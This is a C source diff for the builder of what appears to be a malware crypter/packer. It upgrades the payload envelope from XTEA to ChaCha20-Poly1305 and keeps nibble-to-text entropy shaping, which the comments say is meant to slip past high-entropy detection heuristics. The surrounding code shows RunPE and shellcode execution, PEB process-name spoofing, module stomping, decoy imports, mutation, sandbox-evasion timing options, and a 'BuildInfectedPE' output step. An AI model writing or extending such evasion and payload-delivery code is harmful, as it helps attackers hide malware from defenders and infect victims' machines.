@@ -26,8 +26,9 @@
 #include "..\Engine\DecoyImports.h"
 #include "..\Engine\EntropyCodec.h"
 #include "..\Engine\PeBuilder.h"
+#include "..\Engine\PayloadAead.h"
+#include "..\Engine\PayloadEnvelope.h"
 #include "..\Engine\MutationEngine.h"
-#include "..\Engine\Xtea.h"
 #include "..\Engine\OpsecFlags.h"
 #include "PeSigning.h"
 #include "CloneMeta.h"
@@ -36,14 +37,102 @@
 #pragma comment(lib, "Crypt32.lib")
 #pragma comment(lib, "imagehlp.lib")
 
-/* Djb2 with caller-supplied seed — seed is key_salt[0] (per-build CryptGenRandom).
- * Eliminates the fixed 0xDEADC0DE constant from both Builder and stub.bin. */
+/* Djb2 with caller-supplied seed — seed is the first DWORD of the per-build
+ * v2 key material.  Eliminates the fixed 0xDEADC0DE constant from both Builder
+ * and stub.bin. */
 static DWORD BuilderDjb2A(const char* s, DWORD seed) {
     DWORD h = seed;
     int   c;
     if (!s) return 0;
     while ((c = *s++)) h = ((h << 5) + h) + c;
     return h;
+}
+
+static BOOL GenerateBuildRandom(BYTE* out, DWORD len) {
+    HCRYPTPROV hProv = 0;
+    BOOL ok = FALSE;
+    if (CryptAcquireContextA(&hProv, NULL, NULL, PROV_RSA_FULL, CRYPT_VERIFYCONTEXT)) {
+        ok = CryptGenRandom(hProv, len, out);
+        CryptReleaseContext(hProv, 0);
+    }
+    return ok;
+}
+
+static void CopyBuildString(char* dst, size_t cap, const char* src) {
+    if (!dst || cap == 0) return;
+    dst[0] = '\0';
+    if (!src || !*src) return;
+    size_t len = strlen(src);
+    if (len >= cap) len = cap - 1;
+    memcpy(dst, src, len);
+    dst[len] = '\0';
+}
+
+/* Build the v2 resource:
+ *   entropy_encoded(control_record || payload_record) || footer
+ * The caller owns the returned HeapAlloc buffer. */
+static BOOL BuildV2Resource(const PAYLOAD_METADATA_V2* meta,
+                            const BYTE* payload, DWORD payloadLen,
+                            const BYTE key[POLY_AEAD_KEY_LEN],
+                            const BYTE nonceControl[POLY_AEAD_NONCE_LEN],
+                            const BYTE noncePayload[POLY_AEAD_NONCE_LEN],
+                            BYTE** outResource, DWORD* outSize) {
+    if (!meta || !payload || !payloadLen || !key || !nonceControl ||
+        !noncePayload || !outResource || !outSize) return FALSE;
+
+    *outResource = NULL;
+    *outSize = 0;
+
+    PAYLOAD_FOOTER footer;
+    PayloadFormat_InitFooter(&footer, key, nonceControl, noncePayload,
+                             (DWORD)sizeof(*meta), payloadLen);
+
+    SIZE_T controlSize = sizeof(*meta) + POLY_AEAD_TAG_LEN;
+    SIZE_T payloadCipherSize = (SIZE_T)payloadLen + POLY_AEAD_TAG_LEN;
+    SIZE_T decodedSize = controlSize + payloadCipherSize;
+    SIZE_T encodedSize = decodedSize * 2;
+    SIZE_T resourceSize = encodedSize + sizeof(footer);
+    if (decodedSize > 0xFFFFFFFFu || resourceSize > 0xFFFFFFFFu) return FALSE;
+
+    BYTE* control = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, controlSize);
+    BYTE* payloadCipher = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, payloadCipherSize);
+    BYTE* records = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, decodedSize);
+    BYTE* encoded = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, encodedSize);
+    BYTE* resource = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, resourceSize);
+    BOOL ok = FALSE;
+
+    if (!control || !payloadCipher || !records || !encoded || !resource) goto cleanup;
+
+    if (!PayloadAead_Seal(key, nonceControl, (const BYTE*)&footer, sizeof(footer),
+                          (const BYTE*)meta, sizeof(*meta), control,
+                          control + sizeof(*meta))) goto cleanup;
+    if (!PayloadAead_Seal(key, noncePayload, (const BYTE*)&footer, sizeof(footer),
+                          payload, payloadLen, payloadCipher,
+                          payloadCipher + payloadLen)) goto cleanup;
+
+    memcpy(records, control, controlSize);
+    memcpy(records + controlSize, payloadCipher, payloadCipherSize);
+
+    BYTE entropyAlphabet[16];
+    EntropyDeriveAlphabet(key, entropyAlphabet);
+    EntropyEncode(records, (DWORD)decodedSize, encoded, entropyAlphabet);
+
+    memcpy(resource, encoded, encodedSize);
+    memcpy(resource + encodedSize, &footer, sizeof(footer));
+
+    *outResource = resource;
+    *outSize = (DWORD)resourceSize;
+    resource = NULL;
+    ok = TRUE;
+
+cleanup:
+    SecureZeroMemory(&footer, sizeof(footer));
+    if (control) { SecureZeroMemory(control, controlSize); HeapFree(GetProcessHeap(), 0, control); }
+    if (payloadCipher) { SecureZeroMemory(payloadCipher, payloadCipherSize); HeapFree(GetProcessHeap(), 0, payloadCipher); }
+    if (records) { SecureZeroMemory(records, decodedSize); HeapFree(GetProcessHeap(), 0, records); }
+    if (encoded) { SecureZeroMemory(encoded, encodedSize); HeapFree(GetProcessHeap(), 0, encoded); }
+    if (resource) HeapFree(GetProcessHeap(), 0, resource);
+    return ok;
 }
 
 /* Pool of System32 process names used for PEB spoofing when --spoof-name is not specified. */
@@ -257,7 +346,7 @@ static BOOL ParseArgs(int argc, char* argv[], BUILD_CONFIG* cfg) {
             }
         }
         else if (_stricmp(argv[i], "--export") == 0 && i + 1 < argc) {
-            /* Store raw name — hash computed after key_salt is known */
+            /* Store raw name — hash computed after v2 key material is known */
             strncpy_s(cfg->exportName, sizeof(cfg->exportName), argv[++i], sizeof(cfg->exportName) - 1);
             cfg->exportName[sizeof(cfg->exportName) - 1] = '\0';
         }
@@ -495,13 +584,12 @@ static BOOL ResolveStubPath(BUILD_CONFIG* cfg) {
 }
 
 /* -------------------------------------------------------------------------
- *  --verify: structural validation of a packed output
+ *  --verify: v2 envelope validation of a packed output
  *
  *  Proves a build is structurally sound without executing it.  Everything is
- *  read-only: the file is mapped as a data image, the metadata block is located
- *  exactly the way the Stub locates it at runtime (magic == XOR of the four
- *  key_salt DWORDs) and the sizes recorded there are cross-checked against the
- *  physical resource length.
+ *  read-only: the file is mapped as a data image, the v2 footer is located by
+ *  the same parser as the Stub, entropy decoding is repeated, and both AEAD
+ *  records are authenticated before their sizes are reported.
  *
  *  Returns 0 when every check passes, 1 otherwise — becomes the process exit code.
  * ------------------------------------------------------------------------- */
@@ -546,10 +634,13 @@ static int VerifyPackedFile(const char* path)
     HRSRC            hRes      = NULL;
     DWORD            resSize   = 0;
     BYTE*            pData     = NULL;
-    BYTE*            pMagic    = NULL;
-    DWORD            metaStart = 0;
-    DWORD            padding   = 0;
-    PAYLOAD_METADATA meta;
+    BYTE*            decoded   = NULL;
+    SIZE_T           encodedSize = 0;
+    SIZE_T           decodedSize = 0;
+    SIZE_T           controlCipherSize = 0;
+    DWORD            fmtErr    = 0;
+    PAYLOAD_FOOTER   footer;
+    PAYLOAD_METADATA_V2 meta;
     RCDATA_ID_CTX    idCtx     = {0, FALSE, 0, {0}};
     LANGID           langId    = MAKELANGID(LANG_NEUTRAL, SUBLANG_NEUTRAL);
     LPCSTR           resName   = NULL;
@@ -627,80 +718,61 @@ static int VerifyPackedFile(const char* path)
     if (idCtx.isIntId) printf("[+] RT_RCDATA id: %u (0x%04X)\n", (unsigned)idCtx.id, (unsigned)idCtx.id);
     else               printf("[+] RT_RCDATA name: %s\n", idCtx.name);
 
-    /* ---- 3. Resource must at least hold a block plus one blob byte ------ */
-    if (resSize < sizeof(PAYLOAD_METADATA) + 1) {
-        printf("[!] FAIL: resource too small (%lu bytes, need > %lu)\n",
-               resSize, (DWORD)sizeof(PAYLOAD_METADATA));
+    /* ---- 3. Locate and validate the v2 footer ---------------------------- */
+    if (!PayloadFormat_LocateFooter(pData, resSize, &footer, &encodedSize, &fmtErr)) {
+        printf("[!] FAIL: no valid v2 footer (error %lu); v1/XTEA artifacts are not supported\n",
+               fmtErr);
         goto cleanup;
     }
 
-    /* ---- 4. Locate the metadata block -----------------------------------
-     * UpdateResource may append alignment padding after the data, so probe
-     * magic at every DWORD position in the last 128 bytes — same scan window
-     * as Stub/Payload.c.  A candidate is valid when magic equals the XOR of
-     * the four key_salt words preceding it; there is no fixed constant. */
-    {
-        DWORD searchLimit = (resSize > 128) ? 128 : resSize;
-
-        for (DWORD i = 0; i < searchLimit; i++) {
-            BYTE*             pCand     = pData + resSize - 4 - i;
-            PAYLOAD_METADATA* pMetaCand;
-
-            if ((DWORD)(pCand - pData) < (DWORD)offsetof(PAYLOAD_METADATA, magic)) break;
-
-            pMetaCand = (PAYLOAD_METADATA*)(pCand - offsetof(PAYLOAD_METADATA, magic));
-            if (*(DWORD*)pCand == (pMetaCand->key_salt[0] ^ pMetaCand->key_salt[1] ^
-                                   pMetaCand->key_salt[2] ^ pMetaCand->key_salt[3])) {
-                pMagic = pCand;
-                break;
-            }
-        }
-    }
-    if (!pMagic) {
-        printf("[!] FAIL: no PAYLOAD_METADATA block in the last 128 bytes "
-               "(magic != XOR(key_salt))\n");
+    decodedSize = PayloadFormat_DecodedSize(&footer);
+    if (decodedSize == 0 || decodedSize > 0xFFFFFFFFu) {
+        printf("[!] FAIL: invalid v2 decoded size\n");
         goto cleanup;
     }
 
-    metaStart = (DWORD)(pMagic - pData) - (DWORD)offsetof(PAYLOAD_METADATA, magic);
-    memcpy(&meta, pMagic - offsetof(PAYLOAD_METADATA, magic), sizeof(meta));
-
-    /* flags sits in the XTEA-encrypted tail; decrypt a local copy only to
-     * report the payload type — no check below depends on it. */
-    Xtea_CryptMetadata((PBYTE)&meta + METADATA_ENC_OFFSET, METADATA_ENC_LENGTH, meta.key_salt);
-
-    /* ---- 5. Size sanity, mirroring the Stub's own gates ----------------- */
-    if (meta.blobSize == 0) {
-        printf("[!] FAIL: metadata blobSize is 0\n");
+    decoded = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, decodedSize);
+    if (!decoded) {
+        printf("[!] FAIL: cannot allocate v2 decode buffer\n");
         goto cleanup;
     }
-    if (meta.stubSize == 0 || meta.stubSize >= meta.blobSize) {
-        printf("[!] FAIL: stubSize %lu not in (0, blobSize %lu)\n",
-                meta.stubSize, meta.blobSize);
+    if (!PayloadFormat_DecodeRecords(pData, encodedSize, &footer,
+                                     decoded, decodedSize, &fmtErr)) {
+        printf("[!] FAIL: entropy decode failed (error %lu)\n", fmtErr);
         goto cleanup;
     }
 
-    /* Layout: [encoded blob = blobSize*2][metadata 280 B][UpdateResource padding].
-     * padding is the slack the scan stepped over (bounded by the 128 B window);
-     * blobSize*2 == metaStart proves the blob accounts for every byte in front
-     * of the block, i.e. resourceSize == blobSize*2 + sizeof(meta) + padding. */
-    padding = resSize - metaStart - (DWORD)sizeof(PAYLOAD_METADATA);
-    if ((DWORD64)meta.blobSize * 2 != (DWORD64)metaStart) {
-        printf("[!] FAIL: blobSize*2 (%llu) != blob offset in resource "
-               "(%lu of %lu, padding %lu)\n",
-               (unsigned long long)meta.blobSize * 2, metaStart, resSize, padding);
+    controlCipherSize = (SIZE_T)footer.control_plain_len + POLY_AEAD_TAG_LEN;
+    if (!PayloadFormat_OpenControl(&footer, decoded, &meta, &fmtErr)) {
+        printf("[!] FAIL: control AEAD authentication failed (error %lu)\n", fmtErr);
+        goto cleanup;
+    }
+    if (!PayloadFormat_OpenPayload(&footer, decoded + controlCipherSize, &fmtErr)) {
+        printf("[!] FAIL: payload AEAD authentication failed (error %lu)\n", fmtErr);
         goto cleanup;
     }
 
+    if (meta.stub_size == 0 || meta.stub_size >= footer.payload_plain_len) {
+        printf("[!] FAIL: metadata stubSize %lu not in (0, payload %lu)\n",
+               meta.stub_size, footer.payload_plain_len);
+        goto cleanup;
+    }
+
+    printf("[+] Format: v%u / ChaCha20-Poly1305\n", (unsigned)footer.format_version);
+    printf("[+] Control record: %lu plaintext + %u tag bytes\n",
+           footer.control_plain_len, (unsigned)POLY_AEAD_TAG_LEN);
+    printf("[+] Payload record: %lu plaintext + %u tag bytes\n",
+           footer.payload_plain_len, (unsigned)POLY_AEAD_TAG_LEN);
     printf("[+] Payload type: %s\n",
            (meta.flags & PAYLOAD_FLAG_IS_SHELLCODE) ? "shellcode (direct exec)" : "PE (RunPE)");
-    printf("[+] origSize: %lu\n", meta.origSize);
-    printf("[+] blobSize: %lu\n", meta.blobSize);
-    printf("[+] stubSize: %lu\n", meta.stubSize);
+    printf("[+] origSize: %lu\n", meta.orig_size);
+    printf("[+] stubSize: %lu\n", meta.stub_size);
     printf("[+] OK\n");
     ret = 0;
 
 cleanup:
+    if (decoded) SecureZeroMemory(decoded, decodedSize);
+    if (decoded) HeapFree(GetProcessHeap(), 0, decoded);
     if (hMod)    FreeLibrary(hMod);
     if (fileBuf) HeapFree(GetProcessHeap(), 0, fileBuf);
     return ret;
@@ -726,7 +798,7 @@ int main(int argc, char* argv[]) {
 
   BUILD_CONFIG cfg;
   BuildConfig_Defaults(&cfg);
-  DWORD exportHash = 0;   /* derived post-parse from cfg.exportName + key_salt[0] */
+  DWORD exportHash = 0;   /* derived after key generation from cfg.exportName + key[0..3] */
 
   if (!ParseArgs(argc, argv, &cfg)) {
       PrintUsage();
@@ -793,7 +865,7 @@ int main(int argc, char* argv[]) {
    * dominate.  A threshold of <=4 non-zero bytes cleanly separates the two
    * classes in practice (and tolerates the occasional non-standard PE).
    *
-   * The entire pipeline (compress → inner-encrypt → mutate → XTEA → .rsrc)
+   * The entire pipeline (compress → inner-encrypt → mutate → v2 AEAD → .rsrc)
    * is identical for both formats — only the Stub execution path differs. */
   BOOL bIsRealPE = FALSE;
   if (rawTargetSize >= 0x40 &&
@@ -922,73 +994,80 @@ int main(int argc, char* argv[]) {
   /* Zero cipher key — key is now embedded in the mutated stub; no longer needed */
   SecureZeroMemory(&cipherKey, sizeof(cipherKey));
 
-  /* STEP 7: Per-build XTEA key salt + outer encryption
+  /* STEP 7: v2 key material and nonces.
    *
-   * CryptGenRandom produces 16 random bytes (= 4 DWORDs) that are:
-   *   1. XOR'd into the stack-constructed base key  →  unique XTEA key per build
-   *   2. Stored plaintext in the .rsrc metadata block  →  Stub reads and applies them
-   *
-   * Without the salt every build would share the same XTEA key (stack construction
-   * uses only fixed mathematical constants).  With the salt, an analyst must break
-   * the key independently for each packed file. */
-  printf("[*] Phase 7: Generating per-build XTEA key salt (CryptGenRandom)...\n");
-  DWORD key_salt[4] = { 0 };
-  {
-      HCRYPTPROV hProv = 0;
-      if (!CryptAcquireContextA(&hProv, NULL, NULL, PROV_RSA_FULL, CRYPT_VERIFYCONTEXT) ||
-          !CryptGenRandom(hProv, sizeof(key_salt), (BYTE*)key_salt)) {
-          fprintf(stderr, "[!] ERROR: CryptGenRandom failed for XTEA salt.\n");
-          HeapFree(GetProcessHeap(), 0, mutated.pBuffer);
-          HeapFree(GetProcessHeap(), 0, compressedBuffer);
-          return 1;
-      }
-      CryptReleaseContext(hProv, 0);
-  }
-
-  /* Compute export hash NOW — uses key_salt[0] as the per-build seed.
-   * This eliminates the fixed 0xDEADC0DE constant from both Builder and stub.bin.
-   * Stub reads key_salt[0] from .rsrc (before zeroing) and passes it to RunPE(). */
-  if (cfg.exportName[0] != '\0' && !(cfg.opsecFlags & PAYLOAD_FLAG_IS_SHELLCODE)) {
-      exportHash = BuilderDjb2A(cfg.exportName, key_salt[0]);
-      printf("[+] Export hash: 0x%08X  (seed=key_salt[0]=0x%08X, name=\"%s\")\n",
-             exportHash, key_salt[0], cfg.exportName);
-  }
-  SecureZeroMemory(cfg.exportName, sizeof(cfg.exportName));
-
-  printf("[*] Phase 8: XTEA outer encryption...\n");
-  DWORD xteaKey[4];
-  Xtea_DeriveKey(xteaKey, key_salt);
-  Xtea_Crypt(mutated.pBuffer, mutated.totalSize, xteaKey);
-  printf("[+] XTEA done - key: %08X %08X %08X %08X  salt: %08X %08X %08X %08X\n",
-         xteaKey[0], xteaKey[1], xteaKey[2], xteaKey[3],
-         key_salt[0], key_salt[1], key_salt[2], key_salt[3]);
-
-  /* Zero XTEA key from stack — key_salt is still needed for BuildInfectedPE */
-  SecureZeroMemory(xteaKey, sizeof(xteaKey));
-
-  /* STEP 8.5: Entropy shaping — map every byte of the XTEA blob to two symbols
-   * of a per-build 24-symbol alphabet (a-z, 0-9, space; drawn by
-   * EntropyDeriveAlphabet, seeded with key_salt — no fixed cross-sample
-   * charset).  A raw XTEA blob sits at ~8 bits/byte and trips every
-   * "high-entropy resource" heuristic; after shaping the .rsrc payload
-   * measures ~4.58 bits/byte over printable text characters, with digits and
-   * spaces mixed in instead of a uniform lowercase-only stream.
-   * Cost: 2x resource size.  metadata.blobSize keeps the DECODED size. */
-  printf("[*] Phase 8.5: Entropy shaping (nibble-to-text encoding)...\n");
-  BYTE entropyAlphabet[16];
-  EntropyDeriveAlphabet((const BYTE*)key_salt, entropyAlphabet);
-  DWORD decodedBlobSize = (DWORD)mutated.totalSize;
-  DWORD encodedSize     = decodedBlobSize * 2;
-  BYTE* encodedBuffer   = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, encodedSize);
-  if (!encodedBuffer) {
-      fprintf(stderr, "[!] ERROR: Failed to allocate entropy-encode buffer.\n");
+   * The 32-byte key is embedded in the v2 footer.  ChaCha20-Poly1305 protects
+   * the resource and authenticates it, but this remains an obfuscation layer,
+   * not confidentiality against an analyst who possesses the binary. */
+  printf("[*] Phase 7: Generating v2 key material and nonces...\n");
+  BYTE payloadKey[POLY_AEAD_KEY_LEN] = { 0 };
+  BYTE nonceControl[POLY_AEAD_NONCE_LEN] = { 0 };
+  BYTE noncePayload[POLY_AEAD_NONCE_LEN] = { 0 };
+  if (!GenerateBuildRandom(payloadKey, sizeof(payloadKey)) ||
+      !GenerateBuildRandom(nonceControl, sizeof(nonceControl)) ||
+      !GenerateBuildRandom(noncePayload, sizeof(noncePayload))) {
+      fprintf(stderr, "[!] ERROR: CryptGenRandom failed for v2 key material.\n");
       HeapFree(GetProcessHeap(), 0, mutated.pBuffer);
       HeapFree(GetProcessHeap(), 0, compressedBuffer);
       return 1;
   }
-  EntropyEncode(mutated.pBuffer, decodedBlobSize, encodedBuffer, entropyAlphabet);
-  printf("[+] Entropy shaped: %lu -> %lu bytes (alphabet=%.16s..., ~4.58 bits/byte)\n",
-         decodedBlobSize, encodedSize, entropyAlphabet);
+  while (memcmp(nonceControl, noncePayload, sizeof(nonceControl)) == 0) {
+      if (!GenerateBuildRandom(noncePayload, sizeof(noncePayload))) {
+          fprintf(stderr, "[!] ERROR: CryptGenRandom failed for payload nonce.\n");
+          SecureZeroMemory(payloadKey, sizeof(payloadKey));
+          HeapFree(GetProcessHeap(), 0, mutated.pBuffer);
+          HeapFree(GetProcessHeap(), 0, compressedBuffer);
+          return 1;
+      }
+  }
+
+  DWORD exportSeed = 0;
+  memcpy(&exportSeed, payloadKey, sizeof(exportSeed));
+
+  /* Compute export hash NOW — uses the first key DWORD as the per-build seed.
+   * Stub reads the same value from the authenticated footer before wiping it. */
+  if (cfg.exportName[0] != '\0' && !(cfg.opsecFlags & PAYLOAD_FLAG_IS_SHELLCODE)) {
+      exportHash = BuilderDjb2A(cfg.exportName, exportSeed);
+      printf("[+] Export hash: 0x%08X  (seed=key[0..3]=0x%08X, name=\"%s\")\n",
+             exportHash, exportSeed, cfg.exportName);
+  }
+  SecureZeroMemory(cfg.exportName, sizeof(cfg.exportName));
+
+  /* Build the plaintext metadata block.  It is sealed into control_record;
+   * only the footer and the two AEAD tags are visible in the file. */
+  PAYLOAD_METADATA_V2 meta;
+  SecureZeroMemory(&meta, sizeof(meta));
+  meta.orig_size = (DWORD)rawTargetSize;
+  meta.stub_size = (DWORD)mutated.stubSize;
+  meta.export_hash = exportHash;
+  meta.dll_idx[0] = cfg.dll_indices[0];
+  meta.dll_idx[1] = cfg.dll_indices[1];
+  meta.dll_idx[2] = cfg.dll_indices[2];
+  CopyBuildString(meta.export_arg, sizeof(meta.export_arg), cfg.exportArg);
+  CopyBuildString(meta.spoof_exe, sizeof(meta.spoof_exe), cfg.spoofExe);
+  CopyBuildString(meta.semaphore_name, sizeof(meta.semaphore_name),
+                  cfg.semaphoreName[0] ? cfg.semaphoreName : NULL);
+  meta.sleep_fwd_ms = cfg.sleepFwdMs;
+  meta.uptime_min = cfg.uptimeMin;
+  meta.hammer_ms = cfg.hammerMs;
+  meta.flags = cfg.opsecFlags;
+
+  printf("[*] Phase 8: ChaCha20-Poly1305 v2 envelope...\n");
+  BYTE* resourceBuffer = NULL;
+  DWORD resourceSize = 0;
+  if (!BuildV2Resource(&meta, mutated.pBuffer, (DWORD)mutated.totalSize,
+                       payloadKey, nonceControl, noncePayload,
+                       &resourceBuffer, &resourceSize)) {
+      fprintf(stderr, "[!] ERROR: Failed to build v2 resource.\n");
+      SecureZeroMemory(payloadKey, sizeof(payloadKey));
+      HeapFree(GetProcessHeap(), 0, mutated.pBuffer);
+      HeapFree(GetProcessHeap(), 0, compressedBuffer);
+      return 1;
+  }
+  SecureZeroMemory(&meta, sizeof(meta));
+  SecureZeroMemory(payloadKey, sizeof(payloadKey));
+  printf("[+] v2 resource built: %lu bytes (control + payload AEAD, entropy-encoded)\n",
+         resourceSize);
 
   /* STEP 9: Verify that at least one preset DLL has an executable section
    *           large enough to hold the mutated decryptor.
@@ -1086,17 +1165,7 @@ int main(int argc, char* argv[]) {
   printf("[*] Module-stomp preset: DLL pool indices [%u, %u, %u]\n",
          cfg.dll_indices[0], cfg.dll_indices[1], cfg.dll_indices[2]);
   BOOL bBuildOk = BuildInfectedPE(cfg.stubPath, cfg.outputPath,
-                                  encodedBuffer, encodedSize,
-                                  rawTargetSize, (DWORD)mutated.stubSize,
-                                  decodedBlobSize,
-                                  key_salt, cfg.dll_indices,
-                                  exportHash, cfg.exportArg,
-                                  cfg.spoofExe,
-                                  cfg.semaphoreName[0] ? cfg.semaphoreName : NULL,
-                                  cfg.sleepFwdMs,
-                                  cfg.uptimeMin,
-                                  cfg.hammerMs,
-                                  cfg.opsecFlags);
+                                  resourceBuffer, resourceSize);
 
   /* STEP 10.5: Manifest — must come AFTER BuildInfectedPE (Phase 10)
    * because Phase 10's BeginUpdateResourceA rewrites .rsrc entirely, erasing anything written
@@ -1214,17 +1283,16 @@ int main(int argc, char* argv[]) {
       fprintf(stderr, "\n[!] === Build failed. ===\n");
   }
 
-  /* Zero key_salt after BuildInfectedPE — it has been embedded in .rsrc */
-  SecureZeroMemory(key_salt, sizeof(key_salt));
-
-  /* Cleanup — zero sensitive buffers before freeing */
+  /* Cleanup — zero sensitive buffers before freeing.  The v2 footer key is
+   * public by design (embedded in the artifact), but the plaintext staging
+   * buffers are still wiped. */
+  if (resourceBuffer) {
+      SecureZeroMemory(resourceBuffer, resourceSize);
+      HeapFree(GetProcessHeap(), 0, resourceBuffer);
+  }
   if (mutated.pBuffer) {
       SecureZeroMemory(mutated.pBuffer, mutated.totalSize);
       HeapFree(GetProcessHeap(), 0, mutated.pBuffer);
-  }
-  if (encodedBuffer) {
-      SecureZeroMemory(encodedBuffer, encodedSize);
-      HeapFree(GetProcessHeap(), 0, encodedBuffer);
   }
   if (compressedBuffer) {
       SecureZeroMemory(compressedBuffer, compressedSize);
